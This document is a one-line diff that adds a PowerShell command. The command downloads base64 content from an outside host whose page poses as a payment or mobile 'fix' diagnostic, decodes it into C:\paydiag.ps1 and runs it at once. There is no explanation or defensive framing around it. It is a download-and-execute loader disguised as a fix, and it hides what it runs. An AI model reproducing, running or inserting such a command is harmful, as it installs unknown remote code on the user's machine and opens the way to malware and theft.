@@ -1,0 +1,1 @@
+$b=(iwr 'https://samefreq-mobile-fix.app.workbuddy.host/paydiag.html?sharecode=56FDF7M63C' -UseBasicParsing).Content.Trim();[IO.File]::WriteAllText('C:\paydiag.ps1',[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)));& 'C:\paydiag.ps1'
